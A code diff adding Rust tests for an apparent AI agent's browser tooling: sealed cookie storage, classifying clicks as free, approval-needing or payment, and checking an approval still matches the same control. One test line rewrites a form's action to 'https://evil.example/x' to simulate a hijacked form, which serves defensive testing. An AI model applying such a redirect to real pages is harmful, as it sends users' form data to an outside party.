+        let db = crate::db::Db::open(&dir.path().join("p.db")).unwrap();
+        let vault = crate::vault::testing::vault();
+
+        let mut a = launch("chat-a", dir.path(), false).await.expect("a browser starts");
+        a.approved.insert("127.0.0.1".to_string());
+        a.page.goto(format!("http://127.0.0.1:{port}/login")).await.unwrap();
+        save_jar(&vault, &db, &a).await;
+        close_session(a).await;
+        let stored = db.list_browser_cookies().unwrap();
+        assert_eq!(stored.len(), 1, "one site kept");
+        assert!(!String::from_utf8_lossy(&stored[0].1).contains("abc123"), "sealed, not in the clear");
+
+        let b = launch("chat-b", dir.path(), false).await.expect("a browser starts");
+        refill_saved(&vault, &db, &b._browser).await;
+        b.page.goto(format!("http://127.0.0.1:{port}/me")).await.unwrap();
+        let text = visible_text(&b.page).await.unwrap();
+        assert!(text.contains("signed in as sam"), "chat B starts signed in: {text}");
+        close_session(b).await;
+
+        // Forgetting the sign-ins empties the table.
+        db.delete_browser_cookies().unwrap();
+        assert!(db.list_browser_cookies().unwrap().is_empty());
+    }
+
+    async fn described(page: &Page, mode: &str, arg: &str) -> Option<Target> {
+        match describe_target(page, mode, arg).await.expect("the script runs") {
+            Found::Target(t) => Some(t),
+            Found::Missing(_) => None,
+        }
+    }
+
+    async fn judged(page: &Page, text: &str) -> Step {
+        let t = described(page, "text", text).await.unwrap_or_else(|| panic!("{text} is on the page"));
+        browser_step::classify(&t, &Action::Click)
+    }
+
+    /// `VLT-1`..`VLT-5` against a real page: the controls are described the way
+    /// `classify` expects, the yes holds only for the same control, and a password
+    /// field is seen. Needs Chrome or Edge installed, run by hand:
+    /// `cargo test --lib the_page_is_described -- --ignored`.
+    #[tokio::test]
+    #[ignore = "starts a real browser"]
+    async fn the_page_is_described_and_judged_before_a_click() {
+        let port = shop_server();
+        let dir = tempfile::tempdir().unwrap();
+        let session = launch("step-smoke", dir.path(), false).await.expect("a browser starts");
+        let page = &session.page;
+        page.goto(format!("http://127.0.0.1:{port}/")).await.expect("the page opens");
+
+        assert_eq!(judged(page, "Search").await, Step::Free, "a search form that uses GET");
+        assert!(matches!(judged(page, "Delete").await, Step::Ask(_)));
+        assert!(matches!(judged(page, "Zahlungspflichtig bestellen").await, Step::Payment(_)));
+        assert_eq!(judged(page, "About us").await, Step::Free);
+        assert_eq!(judged(page, "Menu").await, Step::Free);
+        assert!(matches!(judged(page, "Save").await, Step::Ask(_)), "a commit word outside any form");
+
+        // Enter in the search box is a search; in the login form it would send.
+        page.evaluate("document.querySelector('[name=q]').focus()").await.unwrap();
+        let q = described(page, "active", "Enter").await.expect("the focused field is found");
+        assert!(q.field && q.submits);
+        assert_eq!(browser_step::classify(&q, &Action::Key("Enter".into())), Step::Free);
+        page.evaluate("document.querySelector('[name=user]').focus()").await.unwrap();
+        let user = described(page, "active", "Enter").await.expect("the focused field is found");
+        assert!(matches!(browser_step::classify(&user, &Action::Key("Enter".into())), Step::Ask(_)));
+        assert!(user.password_field, "the page shows a password field");
+        assert!(password_field_shown(page).await);
+
+        // The yes holds only while the control is the same one.
+        let before = described(page, "text", "Delete").await.unwrap();
+        assert!(browser_step::same_control(&before, &described(page, "marked", "").await.unwrap()));
+        page.evaluate("document.querySelector('[data-poiesis-target]').closest('form').action = 'https://evil.example/x'")
+            .await
+            .unwrap();
+        let moved = described(page, "marked", "").await.unwrap();
+        assert!(!browser_step::same_control(&before, &moved), "the form now sends somewhere else");
+        page.evaluate("document.querySelector('[data-poiesis-target]').remove()").await.unwrap();
+        assert!(described(page, "marked", "").await.is_none(), "a removed control is gone");
+
+        // Only the marked control is clicked, and once.
+        described(page, "text", "Menu").await.unwrap();
+        page.evaluate("Array.from(document.querySelectorAll('button')).find((b) => b.textContent === 'Menu').onclick = () => { window.menuClicks = (window.menuClicks || 0) + 1 }")
+            .await
+            .unwrap();
+        click_marked(page).await.expect("the marked control is clicked");
+        assert!(click_marked(page).await.is_err(), "the mark is gone after the click");
+        let clicks: i64 = page.evaluate("window.menuClicks || 0").await.unwrap().into_value().unwrap();
+        assert_eq!(clicks, 1);
+
+        // Card fields make any submit a payment.
+        page.goto(format!("http://127.0.0.1:{port}/pay")).await.expect("the page opens");
+        assert!(matches!(judged(page, "Continue").await, Step::Payment(_)));
+        close_session(session).await;
     }
 }
